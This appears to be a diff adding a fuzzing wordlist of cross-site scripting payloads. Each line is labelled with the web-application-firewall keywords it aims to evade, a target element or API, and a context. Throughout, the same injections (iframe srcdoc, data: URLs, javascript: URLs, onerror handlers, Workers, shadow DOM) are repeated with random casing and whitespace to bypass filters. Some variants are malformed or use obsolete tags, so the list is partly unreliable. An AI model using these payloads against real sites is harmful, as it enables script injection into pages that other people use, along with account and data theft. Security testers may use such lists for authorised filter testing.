+[WAF:(),script,onerror|FIELD:function|CONTEXT:js|ENCODING:utf8]`; setInterval(`confirm(1)', 0); //
+[WAF:(),script,onerror|FIELD:function|CONTEXT:js|ENCODING:utf8]'; setInterval('confirM(1)', 0); //
+[WAF:(),script,onerror|FIELD:function|CONTEXT:js|ENCODING:utf8]' ;  setInterval ( 'confirm ( 1 ) ', 0 )  ;  //
+[WAF:(),script,onerror|FIELD:function|CONTEXT:js|ENCODING:utf8]'; setInterval('CoNFiRM(1)', 0); //
+[WAF:(),alert,onerror|FIELD:function|CONTEXT:js|ENCODING:utf8]'; requestAnimationFrame(function(){alert(1)}); //
+[WAF:(),alert,onerror|FIELD:function|CONTEXT:js|ENCODING:utf8]'; requestAnimationFrame(fUncTION(){aleRt(1)}); //
+[WAF:(),alert,onerror|FIELD:function|CONTEXT:js|ENCODING:utf8]' ;  requestAnimationFrame ( function (  )  { alert ( 1 )  }  )  ;  //
+[WAF:(),alert,onerror|FIELD:function|CONTEXT:js|ENCODING:utf8]'; requestAnimationFrame(functIOn(){AleRT(1)}); //
+[WAF:(),alert,onerror|FIELD:function|CONTEXT:js|ENCODING:utf8]'; ReqUestanimatioNFraME(fuNCtioN(){ALErT(1)}); //
+[WAF:(),alert,onerror|FIELD:function|CONTEXT:js|ENCODING:utf8]'; requEstAniMationFRame(funCtion(){AlERt(1)}); //
+[WAF:script,alert|FIELD:import|CONTEXT:js|ENCODING:utf8]'; import('data:text/javascript,alert(1)'); //
+[WAF:script,alert|FIELD:import|CONTEXT:js|ENCODING:utf8]`; import(`data:text/javascript,alert(1)'); //
+[WAF:script,alert|FIELD:import|CONTEXT:js|ENCODING:utf8]'; iMpOrt('data:TEXT/JaVaSCRiPT,aleRt(1)'); //
+[WAF:script,alert|FIELD:import|CONTEXT:js|ENCODING:utf8]' ;  import ( 'data : text/javascript,alert ( 1 ) ' )  ;  //
+[WAF:script,alert|FIELD:import|CONTEXT:js|ENCODING:utf8]'; imPoRt('dAta:tEXt/jAvascript,alErt(1)'); //
+[WAF:script,alert|FIELD:import|CONTEXT:js|ENCODING:utf8]'; import('data:text/javasCRIPT,AlERt(1)'); //
+[WAF:script,alert|FIELD:import|CONTEXT:js|ENCODING:utf8]'; import('data:text/javAScriPt,aLerT(1)'); //
+[WAF:script,alert|FIELD:worker|CONTEXT:js|ENCODING:utf8]'; new Worker('data:text/javascript,alert(1)'); //
+[WAF:script,alert|FIELD:worker|CONTEXT:js|ENCODING:utf8]'; nEw WorkEr('dATa:Text/jaVAScrIpT,aleRT(1)'); //
+[WAF:script,alert|FIELD:worker|CONTEXT:js|ENCODING:utf8]'; new Worker('data:text/JavAScrIpT,AlERt(1)'); //
+[WAF:script,alert|FIELD:worker|CONTEXT:js|ENCODING:utf8]'; new Worker('data:text/JAvaSCripT,aleRt(1)'); //
+[WAF:script,alert|FIELD:worker|CONTEXT:js|ENCODING:utf8]`; new Worker(`data:text/javascript,alert(1)'); //
+[WAF:script,alert|FIELD:worker|CONTEXT:js|ENCODING:utf8]' ;  new Worker ( 'data : text/javascript,alert ( 1 ) ' )  ;  //
+[WAF:script,alert|FIELD:worker|CONTEXT:js|ENCODING:utf8]'; New WorkEr('dAta:tExt/JAvaScrIPT,ALErt(1)'); //
+[WAF:script,onerror|FIELD:blob|CONTEXT:js|ENCODING:utf8]'; new Blob(['<script>alert(1)</script>'], {type: 'text/html'}); //
+[WAF:script,onerror|FIELD:blob|CONTEXT:js|ENCODING:utf8]'; new Blob(['<ScRIpt>alert(1)</ScRIpt>'], {type: 'text/html'}); //
+[WAF:script,onerror|FIELD:blob|CONTEXT:js|ENCODING:utf8]'; new Blob(['<ScRIpT>alErT(1)</ScRIpT>'], {type: 'text/html'}); //
+[WAF:script,onerror|FIELD:blob|CONTEXT:js|ENCODING:utf8]' ;  new Blob ( [' <script> alert ( 1 )  </script> '],  { type :  'text/html' }  )  ;  //
+[WAF:script,onerror|FIELD:blob|CONTEXT:js|ENCODING:utf8]'; new Blob(['<script>ALERt(1)</script>'], {type: 'text/html'}); //
+[WAF:script,onerror|FIELD:blob|CONTEXT:js|ENCODING:utf8]'; new BLob(['<SCrIpt>Alert(1)</ScRipT>'], {TyPe: 'text/Html'}); //
+[WAF:script,onerror|FIELD:blob|CONTEXT:js|ENCODING:utf8]'; new BLoB(['<SCRiPT>AlERT(1)</SCRiPT>'], {TYPe: 'tExT/hTmL'}); //
+[WAF:alert,onerror|FIELD:iframe|CONTEXT:html|ENCODING:utf8]><iframe srcdoc="<script>prompt(1)</script>">
+[WAF:alert,onerror|FIELD:iframe|CONTEXT:html|ENCODING:utf8]><iFrAMe srcdoc="<scRIPt>prompt(1)</scrIpT>">
+[WAF:alert,onerror|FIELD:iframe|CONTEXT:html|ENCODING:utf8]><iframe srcdoc='<script>prompt(1)</script>'>
+[WAF:alert,onerror|FIELD:iframe|CONTEXT:html|ENCODING:utf8]><IFRaMe srcdoc="<ScRIPT>pRoMpT(1)</ScRIPT>">
+[WAF:alert,onerror|FIELD:iframe|CONTEXT:html|ENCODING:utf8]><iframe srcdoc="<scrIpT>PROmpt(1)</scrIpT>">
+[WAF:alert,onerror|FIELD:iframe|CONTEXT:html|ENCODING:utf8]>	<iframe	srcdoc	=	"<script>	prompt	(	1	)		</script>	">
+[WAF:alert,onerror|FIELD:iframe|CONTEXT:html|ENCODING:utf8]><iFrAMe srcdoc="<sCrIpT>prompt(1)</sCrIpT>">
+[WAF:alert,onerror|FIELD:iframe|CONTEXT:html|ENCODING:utf8]><iframe SRCdoc="<ScripT>pRompt(1)</ScripT>">
+[WAF:script|FIELD:sandbox|CONTEXT:html|ENCODING:utf8]><iframe sandbox="allow-scripts" srcdoc="<script>alert(1)</script>">
+[WAF:script|FIELD:sandbox|CONTEXT:html|ENCODING:utf8]><IFRaMe sandbox="allow-ScrIPts" srcdoc="<Script>ALERT(1)</Script>">
+[WAF:script|FIELD:sandbox|CONTEXT:html|ENCODING:utf8]><IfRaME sandbox="allow-scripts" srcdoc="<scRIPT>alert(1)</scRIPT>">
+[WAF:script|FIELD:sandbox|CONTEXT:html|ENCODING:utf8]><iframe sandbox="allow-SCriPts" srcdoc="<SCriPt>AlERt(1)</SCriPt>">
+[WAF:script|FIELD:sandbox|CONTEXT:html|ENCODING:utf8]><iframe sandbox='allow-scripts' srcdoc='<script>alert(1)</script>'>
+[WAF:script|FIELD:sandbox|CONTEXT:html|ENCODING:utf8]> <iframe sandbox = "allow-scripts" srcdoc = "<script> alert ( 1 )  </script> ">
+[WAF:script|FIELD:sandbox|CONTEXT:html|ENCODING:utf8]><IfrAME sAndBox="allow-scriPtS" srcDOc="<Script>aLErt(1)</scRipt>">
+[WAF:script|FIELD:sandbox|CONTEXT:html|ENCODING:utf8]><iframE SanDbox="alLoW-SCRiPTs" srcDoC="<SCRiPT>alERt(1)</SCRiPT>">
+[WAF:onerror|FIELD:object|CONTEXT:html|ENCODING:utf8]><object data="data:text/html,<script>alert(1)</script>">
+[WAF:onerror|FIELD:object|CONTEXT:html|ENCODING:utf8]><object data="data:text/html,<ScRIPt>ALeRT(1)</ScRIPt>">
+[WAF:onerror|FIELD:object|CONTEXT:html|ENCODING:utf8]><OBjeCT data="data:text/html,<sCript>Alert(1)</sCript>">
+[WAF:onerror|FIELD:object|CONTEXT:html|ENCODING:utf8]><oBJeCt data="DAta:text/htMl,<scriPt>aleRt(1)</SCrIpt>">
+[WAF:onerror|FIELD:object|CONTEXT:html|ENCODING:utf8]><OBJeCT data="data:text/html,<scRiPt>alert(1)</scRiPt>">
+[WAF:onerror|FIELD:object|CONTEXT:html|ENCODING:utf8]> <object data = "data : text/html,<script> alert ( 1 )  </script> ">
+[WAF:onerror|FIELD:object|CONTEXT:html|ENCODING:utf8]><objeCT daTA="daTA:texT/hTmL,<SCRIPt>aLErT(1)</SCRIPt>">
+[WAF:|FIELD:embed|CONTEXT:html|ENCODING:utf8]><embed src="data:text/html,<script>alert(1)</script>">
+[WAF:|FIELD:embed|CONTEXT:html|ENCODING:utf8]><embed SRc="DAtA:teXt/htmL,<sCript>alert(1)</sCrIpT>">
+[WAF:|FIELD:embed|CONTEXT:html|ENCODING:utf8]><embEd srC="data:TeXt/htMl,<sCriPT>AlErT(1)</sCriPT>">
+[WAF:|FIELD:embed|CONTEXT:html|ENCODING:utf8]><embed src=`data:text/html,<script>alert(1)</script>`>
+[WAF:|FIELD:embed|CONTEXT:html|ENCODING:utf8]> <embed src = "data : text/html,<script> alert ( 1 )  </script> ">
+[WAF:|FIELD:embed|CONTEXT:html|ENCODING:utf8]><EmbEd src="data:text/html,<sCrIPt>alert(1)</sCrIPt>">
+[WAF:|FIELD:embed|CONTEXT:html|ENCODING:utf8]><EmBed src="data:text/html,<SCRIpT>aleRT(1)</SCRIpT>">
+[WAF:|FIELD:embed|CONTEXT:html|ENCODING:utf8]><embed src="data:text/html,<scRIpT>aLERT(1)</scRIpT>">
+[WAF:script,alert|FIELD:applet|CONTEXT:html|ENCODING:utf8]><applet code="javascript:alert(1)">
+[WAF:script,alert|FIELD:applet|CONTEXT:html|ENCODING:utf8]><applet code="jAvascRIPt:alert(1)">
+[WAF:script,alert|FIELD:applet|CONTEXT:html|ENCODING:utf8]><aPplEt cOde="jAVASCRIpt:ALERT(1)">
+[WAF:script,alert|FIELD:applet|CONTEXT:html|ENCODING:utf8]><applet code="JaVasCrIpT:AlERt(1)">
+[WAF:script,alert|FIELD:applet|CONTEXT:html|ENCODING:utf8]><applet code='javascript:alert(1)'>
+[WAF:script,alert|FIELD:applet|CONTEXT:html|ENCODING:utf8]>	<applet	code	=	"javascript	:	alert	(	1	)	">	
+[WAF:script,alert|FIELD:applet|CONTEXT:html|ENCODING:utf8]><applet code="javASCrIPT:ALeRT(1)">
+[WAF:script,onerror|FIELD:meta|CONTEXT:html|ENCODING:utf8]><meta http-equiv="refresh" content="0;url=javascript:alert(1)">
+[WAF:script,onerror|FIELD:meta|CONTEXT:html|ENCODING:utf8]><mETa http-equiv="refresh" content="0;url=jAVAscrIpt:AlErT(1)">
+[WAF:script,onerror|FIELD:meta|CONTEXT:html|ENCODING:utf8]><meta http-equiv="refresh" content="0;url=jAvaScRiPt:alerT(1)">
+[WAF:script,onerror|FIELD:meta|CONTEXT:html|ENCODING:utf8]><meta hTtP-equIv="rEfrEsh" cONtEnt="0;urL=jaVasCRiPT:AlErT(1)">
+[WAF:script,onerror|FIELD:meta|CONTEXT:html|ENCODING:utf8]><MEtA http-equiv="refresh" content="0;url=javascript:alert(1)">
+[WAF:script,onerror|FIELD:meta|CONTEXT:html|ENCODING:utf8]>	<meta	http-equiv	=	"refresh"	content	=	"0	;	url	=	javascript	:	alert	(	1	)	">	
+[WAF:script,onerror|FIELD:meta|CONTEXT:html|ENCODING:utf8]><mETa http-equIv="refreSh" cONTent="0;uRl=jAvasCript:alErt(1)">
+[WAF:alert,onerror|FIELD:base|CONTEXT:html|ENCODING:utf8]><base href="javascript:alert(1)">
+[WAF:alert,onerror|FIELD:base|CONTEXT:html|ENCODING:utf8]><bAse hreF="javascript:alert(1)">
+[WAF:alert,onerror|FIELD:base|CONTEXT:html|ENCODING:utf8]><base href='javascript:alert(1)'>
+[WAF:alert,onerror|FIELD:base|CONTEXT:html|ENCODING:utf8]>
+<base
+href
+=
+"javascript
+:
+alert
+(
+1
+)
+">
+
+[WAF:alert,onerror|FIELD:base|CONTEXT:html|ENCODING:utf8]><base href="JavAsCrIPT:aleRt(1)">
+[WAF:alert,onerror|FIELD:base|CONTEXT:html|ENCODING:utf8]><base hREF="JAvaScrIpT:aLeRt(1)">
+[WAF:alert,onerror|FIELD:base|CONTEXT:html|ENCODING:utf8]><base href="JAvaScRIPt:aLeRT(1)">
+[WAF:script|FIELD:isindex|CONTEXT:html|ENCODING:utf8]><isindex action="javascript:alert(1)" type="image">
+[WAF:script|FIELD:isindex|CONTEXT:html|ENCODING:utf8]><isindex aCTion="JavaScripT:alerT(1)" type="iMAge">
+[WAF:script|FIELD:isindex|CONTEXT:html|ENCODING:utf8]><isindex action="JavAsCrIpT:aleRt(1)" type="image">
+[WAF:script|FIELD:isindex|CONTEXT:html|ENCODING:utf8]>	<isindex	action	=	"javascript	:	alert	(	1	)	"	type	=	"image">	
+[WAF:script|FIELD:isindex|CONTEXT:html|ENCODING:utf8]><isindex action="JaVAscrIPt:AlerT(1)" type="image">
+[WAF:script|FIELD:isindex|CONTEXT:html|ENCODING:utf8]><isINdeX ActiON="javAscript:aLert(1)" TyPe="image">
+[WAF:onerror|FIELD:form|CONTEXT:html|ENCODING:utf8]><form action="javascript:alert(1)"><input type="submit">
+[WAF:onerror|FIELD:form|CONTEXT:html|ENCODING:utf8]><form action="jAvASCrIPt:AlerT(1)"><input type="submit">
+[WAF:onerror|FIELD:form|CONTEXT:html|ENCODING:utf8]><FORm ACtIoN="JavaScript:aleRt(1)"><Input type="submit">
+[WAF:onerror|FIELD:form|CONTEXT:html|ENCODING:utf8]><fORm action="javascript:alert(1)"><iNpUt type="submit">
+[WAF:onerror|FIELD:form|CONTEXT:html|ENCODING:utf8]><FOrm aCTIon="jAvaScRipT:alerT(1)"><inPUT Type="suBMIt">
+[WAF:onerror|FIELD:form|CONTEXT:html|ENCODING:utf8]><form action=`javascript:alert(1)`><input type=`submit`>
+[WAF:onerror|FIELD:form|CONTEXT:html|ENCODING:utf8]><fORM action="JAVaScRipt:aleRT(1)"><input type="submit">
+[WAF:onerror|FIELD:form|CONTEXT:html|ENCODING:utf8]>	<form	action	=	"javascript	:	alert	(	1	)	">		<input	type	=	"submit">	
+[WAF:|FIELD:button|CONTEXT:html|ENCODING:utf8]><button formaction="javascript:alert(1)">click</button>
+[WAF:|FIELD:button|CONTEXT:html|ENCODING:utf8]><button formaction="JAVAsCrIpt:AlErt(1)">click</button>
+[WAF:|FIELD:button|CONTEXT:html|ENCODING:utf8]><bUttOn FormaCtIon="javASCript:ALert(1)">Click</button>
+[WAF:|FIELD:button|CONTEXT:html|ENCODING:utf8]> <button formaction = "javascript : alert ( 1 ) "> click </button> 
+[WAF:|FIELD:button|CONTEXT:html|ENCODING:utf8]><buTToN formaction="jAVaScRipT:Alert(1)">click</buTToN>
+[WAF:|FIELD:button|CONTEXT:html|ENCODING:utf8]><BUttON formaction="javascript:alert(1)">click</BUttON>
+[WAF:|FIELD:button|CONTEXT:html|ENCODING:utf8]><button ForMaCTioN="JaVasCriPt:alert(1)">cliCK</buttOn>
+[WAF:script,alert|FIELD:input|CONTEXT:html|ENCODING:utf8]><input type="image" src="x" formaction="javascript:alert(1)">
+[WAF:script,alert|FIELD:input|CONTEXT:html|ENCODING:utf8]><inPuT TYpE="imAge" Src="X" fOrMAcTion="JavAScRipt:alErt(1)">
+[WAF:script,alert|FIELD:input|CONTEXT:html|ENCODING:utf8]>	<input	type	=	"image"	src	=	"x"	formaction	=	"javascript	:	alert	(	1	)	">	
+[WAF:script,alert|FIELD:input|CONTEXT:html|ENCODING:utf8]><iNput type="image" src="x" formaction="javascript:alert(1)">
+[WAF:script,alert|FIELD:input|CONTEXT:html|ENCODING:utf8]><InpUT type="image" src="x" formaction="jAVAscRipt:ALErT(1)">
+[WAF:script,alert|FIELD:input|CONTEXT:html|ENCODING:utf8]><InPUt tyPe="iMAgE" src="x" fOrmacTIon="jaVaScrIPt:alErT(1)">
+[WAF:script,alert|FIELD:input|CONTEXT:html|ENCODING:utf8]><input type='image' src='x' formaction='javascript:alert(1)'>
+[WAF:script,alert|FIELD:input|CONTEXT:html|ENCODING:utf8]><input type="image" src="x" formaction="JaVASCrIPt:ALErt(1)">
+[WAF:script,onerror|FIELD:bgsound|CONTEXT:html|ENCODING:utf8]><bgsound src="javascript:alert(1)">
+[WAF:script,onerror|FIELD:bgsound|CONTEXT:html|ENCODING:utf8]><bgsound src='javascript:alert(1)'>
+[WAF:script,onerror|FIELD:bgsound|CONTEXT:html|ENCODING:utf8]><bGSound src="JAVascrIPT:alERT(1)">
+[WAF:script,onerror|FIELD:bgsound|CONTEXT:html|ENCODING:utf8]> <bgsound src = "javascript : alert ( 1 ) "> 
+[WAF:script,onerror|FIELD:bgsound|CONTEXT:html|ENCODING:utf8]><bgsound src="jAVAsCriPT:alerT(1)">
+[WAF:script,onerror|FIELD:bgsound|CONTEXT:html|ENCODING:utf8]><bgsound src="JAVASCRipt:ALERt(1)">
+[WAF:script,onerror|FIELD:bgsound|CONTEXT:html|ENCODING:utf8]><bgsound sRC="javAScRipt:aLeRt(1)">
+[WAF:alert,onerror|FIELD:audio|CONTEXT:html|ENCODING:utf8]><audio src="x" onerror="prompt(1)">
+[WAF:alert,onerror|FIELD:audio|CONTEXT:html|ENCODING:utf8]><auDIo src="x" OneRRoR="prOMPT(1)">
+[WAF:alert,onerror|FIELD:audio|CONTEXT:html|ENCODING:utf8]><audio src="x" OnerRoR="prompt(1)">
+[WAF:alert,onerror|FIELD:audio|CONTEXT:html|ENCODING:utf8]>	<audio	src	=	"x"	onerror	=	"prompt	(	1	)	">	
+[WAF:alert,onerror|FIELD:audio|CONTEXT:html|ENCODING:utf8]><auDIo src="x" onerror="prompt(1)">
+[WAF:alert,onerror|FIELD:audio|CONTEXT:html|ENCODING:utf8]><audio src="x" ONError="ProMpt(1)">
+[WAF:alert,onerror|FIELD:audio|CONTEXT:html|ENCODING:utf8]><auDio srC="x" ONeRroR="PromPT(1)">
+[WAF:alert,onerror|FIELD:audio|CONTEXT:html|ENCODING:utf8]><audio src="X" oNeRror="pROmpt(1)">
+[WAF:script|FIELD:video|CONTEXT:html|ENCODING:utf8]><video src="x" onerror="alert(1)">
+[WAF:script|FIELD:video|CONTEXT:html|ENCODING:utf8]> <video src = "x" onerror = "alert ( 1 ) "> 
+[WAF:script|FIELD:video|CONTEXT:html|ENCODING:utf8]><viDEo sRC="x" oNeRROR="AlERT(1)">
+[WAF:script|FIELD:video|CONTEXT:html|ENCODING:utf8]><video src="x" ONeRRor="alert(1)">
+[WAF:script|FIELD:video|CONTEXT:html|ENCODING:utf8]><viDEO src="x" onerror="alert(1)">
+[WAF:script|FIELD:video|CONTEXT:html|ENCODING:utf8]><video src="x" OnErRoR="ALErT(1)">
+[WAF:script|FIELD:video|CONTEXT:html|ENCODING:utf8]><VIDeO src="x" oneRror="aLeRT(1)">
+[WAF:script|FIELD:video|CONTEXT:html|ENCODING:utf8]><vIdeO src="x" oNErroR="alErT(1)">
+[WAF:script|FIELD:video|CONTEXT:html|ENCODING:utf8]><video src='x' onerror='alert(1)'>
+[WAF:onerror|FIELD:source|CONTEXT:html|ENCODING:utf8]><source src="x" onerror="alert(1)">
+[WAF:onerror|FIELD:source|CONTEXT:html|ENCODING:utf8]> <source src = "x" onerror = "alert ( 1 ) "> 
+[WAF:onerror|FIELD:source|CONTEXT:html|ENCODING:utf8]><souRCE srC="x" OnErROr="aLErT(1)">
+[WAF:onerror|FIELD:source|CONTEXT:html|ENCODING:utf8]><Source src="x" ONeRROr="aleRt(1)">
+[WAF:onerror|FIELD:source|CONTEXT:html|ENCODING:utf8]><source src="x" OneRror="alErT(1)">
+[WAF:onerror|FIELD:source|CONTEXT:html|ENCODING:utf8]><source src="x" ONerror="alERt(1)">
+[WAF:onerror|FIELD:source|CONTEXT:html|ENCODING:utf8]><source src="x" ONErroR="alert(1)">
+[WAF:|FIELD:track|CONTEXT:html|ENCODING:utf8]><track src="x" onerror="alert(1)">
+[WAF:|FIELD:track|CONTEXT:html|ENCODING:utf8]><trACk srC="x" oNErroR="alerT(1)">
+[WAF:|FIELD:track|CONTEXT:html|ENCODING:utf8]><track src="x" ONERroR="aleRT(1)">
+[WAF:|FIELD:track|CONTEXT:html|ENCODING:utf8]><track src="x" OneRROR="alerT(1)">
+[WAF:|FIELD:track|CONTEXT:html|ENCODING:utf8]>
+<track
+src
+=
+"x"
+onerror
+=
+"alert
+(
+1
+)
+">
+
+[WAF:|FIELD:track|CONTEXT:html|ENCODING:utf8]><trAck Src="x" onErRor="alert(1)">
+[WAF:|FIELD:track|CONTEXT:html|ENCODING:utf8]><track src="x" onERRor="alert(1)">
+[WAF:|FIELD:track|CONTEXT:html|ENCODING:utf8]><track src='x' onerror='alert(1)'>
+[WAF:script,alert|FIELD:portal|CONTEXT:html|ENCODING:utf8]><portal src="data:text/html,<script>alert(1)</script>">
+[WAF:script,alert|FIELD:portal|CONTEXT:html|ENCODING:utf8]><portal src="data:text/html,<scrIpt>alert(1)</scrIpt>">
+[WAF:script,alert|FIELD:portal|CONTEXT:html|ENCODING:utf8]><portal src="data:text/html,<SCRiPT>AlERt(1)</SCRiPT>">
+[WAF:script,alert|FIELD:portal|CONTEXT:html|ENCODING:utf8]><portal srC="datA:TexT/htML,<SCRIPt>alErt(1)</SCRIPt>">
+[WAF:script,alert|FIELD:portal|CONTEXT:html|ENCODING:utf8]><portal src="data:text/html,<sCriPt>ALert(1)</sCriPt>">
+[WAF:script,alert|FIELD:portal|CONTEXT:html|ENCODING:utf8]><pOrtAl Src="DatA:TExT/htMl,<SCrIpt>aleRt(1)</scrIpt>">
+[WAF:script,alert|FIELD:portal|CONTEXT:html|ENCODING:utf8]><portal src=`data:text/html,<script>alert(1)</script>`>
+[WAF:script,alert|FIELD:portal|CONTEXT:html|ENCODING:utf8]> <portal src = "data : text/html,<script> alert ( 1 )  </script> ">
+[WAF:script,onerror|FIELD:link|CONTEXT:html|ENCODING:utf8]><link rel="import" href="data:text/html,<script>alert(1)</script>">
+[WAF:script,onerror|FIELD:link|CONTEXT:html|ENCODING:utf8]><LiNk rEl="import" hRef="Data:TexT/hTml,<script>ALERt(1)</script>">
+[WAF:script,onerror|FIELD:link|CONTEXT:html|ENCODING:utf8]><link rel="import" href="data:text/html,<ScrIpt>alERT(1)</ScrIpt>">
+[WAF:script,onerror|FIELD:link|CONTEXT:html|ENCODING:utf8]><lInk rel="import" href="data:text/html,<ScRIpT>alert(1)</ScRIpT>">
+[WAF:script,onerror|FIELD:link|CONTEXT:html|ENCODING:utf8]><linK rel="import" href="data:text/html,<SCripT>aLErt(1)</SCripT>">
+[WAF:script,onerror|FIELD:link|CONTEXT:html|ENCODING:utf8]><liNk ReL="imPort" HreF="dAta:text/hTmL,<ScriPT>aLert(1)</sCript>">
+[WAF:script,onerror|FIELD:link|CONTEXT:html|ENCODING:utf8]>	<link	rel	=	"import"	href	=	"data	:	text/html,<script>	alert	(	1	)		</script>	">
+[WAF:alert,onerror|FIELD:style|CONTEXT:html|ENCODING:utf8]><style>@import 'data:text/css,{}%20*%20{background:url(javascript:prompt(1))}';</style>
+[WAF:alert,onerror|FIELD:style|CONTEXT:html|ENCODING:utf8]><sTYle>@iMpoRT 'data:TexT/css,{}%20*%20{BAcKground:urL(javAScRIPT:PrompT(1))}';</Style>
+[WAF:alert,onerror|FIELD:style|CONTEXT:html|ENCODING:utf8]><style>@import 'data:text/css,{}%20*%20{background:url(JavasCriPT:prOMPT(1))}';</style>
+[WAF:alert,onerror|FIELD:style|CONTEXT:html|ENCODING:utf8]><sTYlE>@impOrt 'DAta:text/Css,{}%20*%20{BacKGround:url(JaVascript:proMpT(1))}';</style>
+[WAF:alert,onerror|FIELD:style|CONTEXT:html|ENCODING:utf8]><style>@import 'data:text/css,{}%20*%20{background:url(JaVascRipt:PROmPt(1))}';</style>
+[WAF:alert,onerror|FIELD:style|CONTEXT:html|ENCODING:utf8]>
+<style>
+@import
+'data
+:
+text/css,
+{
+
+}
+%20*%20
+{
+background
+:
+url
+(
+javascript
+:
+prompt
+(
+1
+)
+
+)
+
+}
+'
+;
+
+</style>
+
+[WAF:script|FIELD:script|CONTEXT:html|ENCODING:utf8]><script src="data:text/javascript,alert(1)"></script>
+[WAF:script|FIELD:script|CONTEXT:html|ENCODING:utf8]><sCRiPt src="data:text/javascript,alert(1)"></sCRiPt>
+[WAF:script|FIELD:script|CONTEXT:html|ENCODING:utf8]><scrIPt src="data:text/JavAsCRipt,ALERt(1)"></scrIPt>
+[WAF:script|FIELD:script|CONTEXT:html|ENCODING:utf8]><sCRiPt SRC="datA:Text/JavaSCriPt,alERt(1)"></sCript>
+[WAF:script|FIELD:script|CONTEXT:html|ENCODING:utf8]> <script src = "data : text/javascript,alert ( 1 ) ">  </script> 
+[WAF:script|FIELD:script|CONTEXT:html|ENCODING:utf8]><sCRiPt src="data:text/JavASCRIpT,alERt(1)"></sCRiPt>
+[WAF:script|FIELD:script|CONTEXT:html|ENCODING:utf8]><sCript sRC="daTa:text/jAVasCRIPT,alERt(1)"></sCript>
+[WAF:onerror|FIELD:noscript|CONTEXT:html|ENCODING:utf8]><noscript><img src="x" onerror="alert(1)"></noscript>
+[WAF:onerror|FIELD:noscript|CONTEXT:html|ENCODING:utf8]><nosCRIPT><Img srC="X" OnErroR="aLERT(1)"></nosCRIPT>
+[WAF:onerror|FIELD:noscript|CONTEXT:html|ENCODING:utf8]><nosCriPT><imG src="x" oNerRor="ALErt(1)"></nosCriPT>
+[WAF:onerror|FIELD:noscript|CONTEXT:html|ENCODING:utf8]><nosCRipt><img src="x" OnERror="aLeRT(1)"></nosCRipt>
+[WAF:onerror|FIELD:noscript|CONTEXT:html|ENCODING:utf8]><noscript><img src="x" ONeRRoR="alert(1)"></noscript>
+[WAF:onerror|FIELD:noscript|CONTEXT:html|ENCODING:utf8]> <noscript>  <img src = "x" onerror = "alert ( 1 ) ">  </noscript> 
+[WAF:onerror|FIELD:noscript|CONTEXT:html|ENCODING:utf8]><noscript><iMg src="x" onerror="alert(1)"></noscript>
+[WAF:onerror|FIELD:noscript|CONTEXT:html|ENCODING:utf8]><noScRIpt><IMg sRc="X" onerRor="ALert(1)"></nOScriPt>
+[WAF:|FIELD:template|CONTEXT:html|ENCODING:utf8]><template><script>alert(1)</script></template>
+[WAF:|FIELD:template|CONTEXT:html|ENCODING:utf8]><template><scRiPT>alert(1)</scRiPT></template>
+[WAF:|FIELD:template|CONTEXT:html|ENCODING:utf8]><template><SCripT>ALeRt(1)</SCripT></template>
+[WAF:|FIELD:template|CONTEXT:html|ENCODING:utf8]><TemplatE><sCrIpT>alErT(1)</sCRiPT></teMplAte>
+[WAF:|FIELD:template|CONTEXT:html|ENCODING:utf8]><template><sCrIPt>aLERt(1)</sCrIPt></template>
+[WAF:|FIELD:template|CONTEXT:html|ENCODING:utf8]><template><ScrIpT>aLeRt(1)</ScrIpT></TeMPlate>
+[WAF:|FIELD:template|CONTEXT:html|ENCODING:utf8]>	<template>		<script>	alert	(	1	)		</script>		</template>	
+[WAF:script,alert|FIELD:slot|CONTEXT:html|ENCODING:utf8]><slot name="x"><script>alert(1)</script></slot>
+[WAF:script,alert|FIELD:slot|CONTEXT:html|ENCODING:utf8]><slot name="x"><ScRipt>alErt(1)</ScRipt></slot>
+[WAF:script,alert|FIELD:slot|CONTEXT:html|ENCODING:utf8]><sLoT NAme="x"><ScrIPT>alERT(1)</ScrIPT></SlOT>
+[WAF:script,alert|FIELD:slot|CONTEXT:html|ENCODING:utf8]>	<slot	name	=	"x">		<script>	alert	(	1	)		</script>		</slot>	
+[WAF:script,alert|FIELD:slot|CONTEXT:html|ENCODING:utf8]><slot name="x"><scriPt>alert(1)</scriPt></slot>
+[WAF:script,alert|FIELD:slot|CONTEXT:html|ENCODING:utf8]><slot name="x"><SCRiPt>ALerT(1)</SCRiPt></slot>
+[WAF:script,alert|FIELD:slot|CONTEXT:html|ENCODING:utf8]><slot name="x"><SCript>alert(1)</script></slot>
+[WAF:script,onerror|FIELD:shadow|CONTEXT:js|ENCODING:utf8]'; el.attachShadow({mode: 'open'}).innerHTML = '<script>alert(1)</script>'; //
+[WAF:script,onerror|FIELD:shadow|CONTEXT:js|ENCODING:utf8]'	;		el.attachShadow	(		{	mode	:		'open'	}		)	.innerHTML		=		'	<script>	alert	(	1	)		</script>	'	;		//
+[WAF:script,onerror|FIELD:shadow|CONTEXT:js|ENCODING:utf8]'; el.AtTacHShadOw({Mode: 'opEn'}).InNerHTmL = '<scrIPt>alERt(1)</scriPt>'; //
+[WAF:script,onerror|FIELD:shadow|CONTEXT:js|ENCODING:utf8]'; el.ATtAChShAdoW({mode: 'opeN'}).innerHTML = '<ScRiPt>ALErt(1)</ScRiPt>'; //
+[WAF:script,onerror|FIELD:shadow|CONTEXT:js|ENCODING:utf8]'; el.attachShadow({mode: 'open'}).innerHTML = '<scRipt>alert(1)</scRipt>'; //
+[WAF:script,onerror|FIELD:shadow|CONTEXT:js|ENCODING:utf8]'; el.attachShadow({mode: 'open'}).innerHTML = '<ScRiPt>aleRT(1)</ScRiPt>'; //
+[WAF:script,onerror|FIELD:shadow|CONTEXT:js|ENCODING:utf8]`; el.attachShadow({mode: `open`}).innerHTML = `<script>alert(1)</script>'; //
+[WAF:script,onerror|FIELD:shadow|CONTEXT:js|ENCODING:utf8]'; el.attachShadow({mode: 'open'}).innerHTML = '<SCRIpt>aLERT(1)</SCRIpt>'; //
+[WAF:alert,onerror|FIELD:custom|CONTEXT:js|ENCODING:utf8]'; customElements.define('x-x', class extends HTMLElement { connectedCallback() { alert(1) } }); //
+[WAF:alert,onerror|FIELD:custom|CONTEXT:js|ENCODING:utf8]'; cUsTomELEmeNts.DefinE('x-X', claSS extendS HTMlElemeNT { conNEcTedCALlBack() { ALeRT(1) } }); //
+[WAF:alert,onerror|FIELD:custom|CONTEXT:js|ENCODING:utf8]'; customElements.define('x-x', class extends HTMLElement { connectedCallback() { aLerT(1) } }); //
+[WAF:alert,onerror|FIELD:custom|CONTEXT:js|ENCODING:utf8]'; cUstomELements.DEfine('x-x', clASs extenDs HTMLeLement { ConnecTEdcallback() { Alert(1) } }); //
